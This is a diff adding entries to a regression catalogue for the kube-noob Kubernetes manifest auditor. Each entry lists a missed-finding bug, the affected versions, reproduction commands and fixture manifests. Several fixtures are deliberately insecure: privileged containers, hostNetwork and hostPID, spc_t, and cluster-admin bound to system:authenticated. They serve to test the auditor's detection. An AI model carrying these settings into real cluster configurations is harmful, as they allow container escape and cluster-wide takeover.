+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0]
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0]
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0]
+  runs:
+  - [audit, -f, pod.yaml]
+  - [gate, -f, pod.yaml]
+  - [verify, -f, pod.yaml]
+  files:
+    pod.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+        securityContext:
+          seLinuxOptions:
+            type: spc_t
+- id: edit-for-an-account
+  title: A binding of the ClusterRole `edit` or `admin` to an account had no finding
+  look: Whoever holds `edit` in every namespace reads every Secret and starts pods as any account. Audit ClusterRoleBindings
+    again.
+  fixed: G534
+  wrongIn:
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0, 0.13.0]
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0]
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0]
+  runs:
+  - [audit, -f, binding.yaml]
+  - [gate, -f, binding.yaml]
+  - [verify, -f, binding.yaml]
+  files:
+    binding.yaml: |
+      apiVersion: rbac.authorization.k8s.io/v1
+      kind: ClusterRoleBinding
+      metadata:
+        name: ci
+      roleRef:
+        apiGroup: rbac.authorization.k8s.io
+        kind: ClusterRole
+        name: edit
+      subjects:
+      - kind: ServiceAccount
+        name: ci
+        namespace: build
+- id: page-of-a-list
+  title: One page of a longer list was audited as the whole list
+  look: An export with `limit` or `--chunk-size` ends with `metadata.continue`. What was on the other pages was never
+    looked at.
+  fixed: G464
+  wrongIn:
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0]
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0]
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0]
+    validate: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0]
+    ksi: [0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0]
+  runs:
+  - [audit, -f, pods.yaml]
+  - [gate, -f, pods.yaml]
+  - [verify, -f, pods.yaml]
+  - [validate, -f, pods.yaml]
+  - [ksi, -f, pods.yaml]
+  files:
+    pods.yaml: |
+      apiVersion: v1
+      kind: List
+      metadata:
+        continue: abc
+        remainingItemCount: 41
+      items:
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: a
+          namespace: shop
+        spec:
+          automountServiceAccountToken: false
+          containers:
+          - name: a
+            image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+            resources:
+              requests:
+                cpu: '1'
+                memory: 64Mi
+              limits:
+                cpu: '1'
+                memory: 64Mi
+            securityContext:
+              allowPrivilegeEscalation: false
+              readOnlyRootFilesystem: true
+              runAsNonRoot: true
+              runAsUser: 10001
+              capabilities:
+                drop:
+                - ALL
+              seccompProfile:
+                type: RuntimeDefault
+- id: link-out-of-the-folder
+  title: A folder passed although a link in it, to files elsewhere, was not followed
+  look: Links to other folders were skipped without a word. Audit what they lead to.
+  fixed: G444
+  wrongIn:
+    validate: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1]
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1]
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1]
+    verify: [0.10.0, 0.11.0, 0.11.1]
+  runs:
+  - [validate, -f, dir]
+  - [audit, -f, dir]
+  - [gate, -f, dir]
+  - [verify, -f, dir]
+  links:
+    dir/sub: ../other
+  files:
+    dir/cm.yaml: |
+      apiVersion: v1
+      kind: ConfigMap
+      metadata:
+        name: a
+        namespace: shop
+      data:
+        a: b
+    other/pod.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: bad
+        namespace: shop
+      spec:
+        containers:
+        - name: a
+          image: x
+          securityContext:
+            privileged: true
+- id: chart-in-the-folder
+  title: A folder passed although the templates of a Helm chart in it were not read
+  look: 'Render the chart and check that: `kube-noob gate --chart DIR`. The templates were named as skipped, and the
+    run passed.'
+  fixed: G445
+  wrongIn:
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1]
+    verify: [0.10.0, 0.11.0, 0.11.1]
+  runs:
+  - [gate, -f, dir]
+  - [verify, -f, dir]
+  files:
+    dir/pod.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+    dir/chart/Chart.yaml: |
+      apiVersion: v2
+      name: web
+      version: 0.1.0
+    dir/chart/values.yaml: |
+      name: web
+    dir/chart/templates/pod.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: {{ .Values.name }}
+      spec:
+        containers:
+        - name: a
+          image: x
+          securityContext: {privileged: true}
+- id: min-severity
+  title: '`--min-severity` hid findings from the exit code and from the score'
+  look: 'Run `audit` again without `--min-severity`: with it, a run passed with high findings that it did not show.'
+  fixed: G455
+  wrongIn:
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0]
+  runs:
+  - [audit, --min-severity, critical, -f, pod.yaml]
+  files:
+    pod.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+        hostNetwork: true
+        hostIPC: false
+- id: validate-undetermined
+  title: '`validate` passed a file with an object that it could not judge'
+  look: Validate files with an API group or a kind that kube-noob does not know again. 0.10.0 wrote `undetermined`
+    and ended with 0, and the two before it did not say even that.
+  fixed: G370
+  wrongIn:
+    validate: [0.9.1, 0.9.2, 0.10.0]
+  runs:
+  - [validate, -f, two.yaml]
+  files:
+    two.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+      ---
+      apiVersion: rbac.k8s.io/v1
+      kind: ClusterRoleBinding
+      metadata:
+        name: ci
+      roleRef:
+        apiGroup: rbac.authorization.k8s.io
+        kind: ClusterRole
+        name: cluster-admin
+      subjects:
+      - kind: Group
+        name: system:authenticated
+        apiGroup: rbac.authorization.k8s.io
+- id: steps-of-a-task
+  title: Privileged containers in a Tekton Task or an Argo Workflow passed
+  look: Containers that stand in `steps`, `sidecars` or a `template` were not seen. Audit those objects again.
+  fixed: G333
+  wrongIn:
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+  runs:
+  - [audit, -f, task.yaml]
+  - [gate, -f, task.yaml]
+  files:
+    task.yaml: |
+      apiVersion: tekton.dev/v1
+      kind: Task
+      metadata:
+        name: build
+        namespace: shop
+      spec:
+        steps:
+        - name: b
+          image: docker:24-dind
+          securityContext:
+            privileged: true
+- id: last-of-two-files
+  title: A command with two `-f` looked only at the last one
+  look: Give one folder, or run it once for each file.
+  fixed: G461
+  wrongIn:
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0]
+    fix: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0]
+    validate: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+      0.11.0, 0.11.1, 0.12.0]
+  runs:
+  - [audit, -f, bad.yaml, -f, good.yaml]
+  - [fix, -f, bad.yaml, -f, good.yaml]
+  - [validate, -f, bad.yaml, -f, good.yaml]
+  right:
+  - 2
+  files:
+    bad.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: bad
+        namespace: shop
+      spec:
+        containers:
+        - name: a
+          image: x
+          securityContext:
+            privileged: true
+    good.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+- id: fix-with-a-finding
+  title: '`fix` ended with 0 beside a critical finding in the file that it wrote'
+  look: Audit what `fix` wrote before you apply it.
+  fixed: G382
+  wrongIn:
+    fix: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0]
+  runs:
+  - [fix, -f, deploy.yaml]
+  files:
+    deploy.yaml: |
+      apiVersion: apps/v1
+      kind: Deployment
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        selector:
+          matchLabels:
+            app: a
+        template:
+          metadata:
+            labels:
+              app: a
+          spec:
+            hostPID: true
+            containers:
+            - name: a
+              image: x
+              securityContext:
+                privileged: true
+- id: netpol-closes-what-comes-in
+  title: '`posture netpol` proposed policies that close everything that comes in'
+  look: 'If you applied a policy that it wrote, look at its `ingress`: an empty list closes the workload.'
+  fixed: G675
+  wrongIn:
+    posture netpol: [0.14.0, 0.15.0, 0.16.0, 0.17.0]
+  runs:
+  - [posture, netpol, -f, objects.yaml, --flows, flows.json, --flows-unfiltered, --window-start, '2026-12-01T00:00:00Z',
+    --window-end, '2026-12-08T00:00:00Z', -n, shop, --format, yaml]
+  says: 'name: kube-noob-observed-deployment-api\n +namespace: shop\n(?:(?!.*kind: ).*\n)*? +ingress: \[\]\n'
+  now: 'name: kube-noob-observed-deployment-api\n +namespace: shop\n(?:(?!.*kind: ).*\n)*? +ingress:\n +- from:'
+  files:
+    objects.yaml: |
+      apiVersion: v1
+      kind: Namespace
+      metadata:
+        name: shop
+      ---
+      apiVersion: v1
+      kind: Namespace
+      metadata:
+        name: kube-system
+      ---
+      apiVersion: apps/v1
+      kind: Deployment
+      metadata:
+        name: web
+        namespace: shop
+      spec:
+        replicas: 1
+        selector:
+          matchLabels: &id001
+            app: web
+        template:
+          metadata:
+            labels: *id001
+          spec:
+            containers:
+            - name: c
+              image: i:1
+      ---
+      apiVersion: apps/v1
+      kind: Deployment
+      metadata:
+        name: api
+        namespace: shop
+      spec:
+        replicas: 1
+        selector:
+          matchLabels: &id001
+            app: api
+        template:
+          metadata:
+            labels: *id001
+          spec:
+            containers:
+            - name: c
+              image: i:1
+      ---
+      apiVersion: apps/v1
+      kind: Deployment
+      metadata:
+        name: coredns
+        namespace: kube-system
+      spec:
+        replicas: 1
+        selector:
+          matchLabels: &id001
+            k8s-app: kube-dns
+        template:
+          metadata:
+            labels: *id001
+          spec:
+            containers:
+            - name: c
+              image: i:1
+      ---
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: web-7d4b9c6f5-x2x1z
+        namespace: shop
+        labels:
+          app: web
+        creationTimestamp: '2026-11-01T00:00:00Z'
+        ownerReferences:
+        - apiVersion: apps/v1
+          kind: ReplicaSet
+          name: web-7d4b9c6f5
+          controller: true
+      spec:
+        nodeName: n1
+        containers:
+        - name: c
+          image: i:1
+      status:
+        phase: Running
+        podIP: 10.0.0.5
+      ---
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: api-7d4b9c6f5-x2x1z
+        namespace: shop
+        labels:
+          app: api
+        creationTimestamp: '2026-11-01T00:00:00Z'
+        ownerReferences:
+        - apiVersion: apps/v1
+          kind: ReplicaSet
+          name: api-7d4b9c6f5
+          controller: true
+      spec:
+        nodeName: n1
+        containers:
+        - name: c
+          image: i:1
+      status:
+        phase: Running
+        podIP: 10.0.0.9
+    flows.json: |
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.1.3"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 9153}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "kube-system", "pod_name": "metrics-5c9f8d7b6-q8w7e", "labels": ["k8s:app=metrics"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.1.3"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 9153}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "kube-system", "pod_name": "metrics-5c9f8d7b6-q8w7e", "labels": ["k8s:app=metrics"]}, "traffic_direction": "INGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.5", "destination": "10.0.0.9"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 8080}}, "source": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.5", "destination": "10.0.0.9"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 8080}}, "source": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.0.5"}, "l4": {"TCP": {"source_port": 8080, "destination_port": 40000}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.0.5"}, "l4": {"TCP": {"source_port": 8080, "destination_port": 40000}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.1.2"}, "l4": {"UDP": {"source_port": 40000, "destination_port": 53}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.1.2"}, "l4": {"UDP": {"source_port": 40000, "destination_port": 53}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.0.9"}, "l4": {"UDP": {"source_port": 53, "destination_port": 40000}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-11-30T23:59:00.123456789Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.0.9"}, "l4": {"UDP": {"source_port": 53, "destination_port": 40000}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-11-30T23:59:00.123456789Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.5", "destination": "10.0.0.9"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 8080}}, "source": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.5", "destination": "10.0.0.9"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 8080}}, "source": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.0.5"}, "l4": {"TCP": {"source_port": 8080, "destination_port": 40000}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.0.5"}, "l4": {"TCP": {"source_port": 8080, "destination_port": 40000}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.1.2"}, "l4": {"UDP": {"source_port": 40000, "destination_port": 53}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.1.2"}, "l4": {"UDP": {"source_port": 40000, "destination_port": 53}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.0.9"}, "l4": {"UDP": {"source_port": 53, "destination_port": 40000}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-04T12:00:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.0.9"}, "l4": {"UDP": {"source_port": 53, "destination_port": 40000}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-04T12:00:00Z"}
+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.5", "destination": "10.0.0.9"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 8080}}, "source": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.5", "destination": "10.0.0.9"}, "l4": {"TCP": {"source_port": 40000, "destination_port": 8080}}, "source": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.0.5"}, "l4": {"TCP": {"source_port": 8080, "destination_port": 40000}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.0.5"}, "l4": {"TCP": {"source_port": 8080, "destination_port": 40000}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "shop", "pod_name": "web-7d4b9c6f5-x2x1z", "labels": ["k8s:app=web"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.1.2"}, "l4": {"UDP": {"source_port": 40000, "destination_port": 53}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.0.9", "destination": "10.0.1.2"}, "l4": {"UDP": {"source_port": 40000, "destination_port": 53}}, "source": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "destination": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "traffic_direction": "EGRESS", "is_reply": false}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.0.9"}, "l4": {"UDP": {"source_port": 53, "destination_port": 40000}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
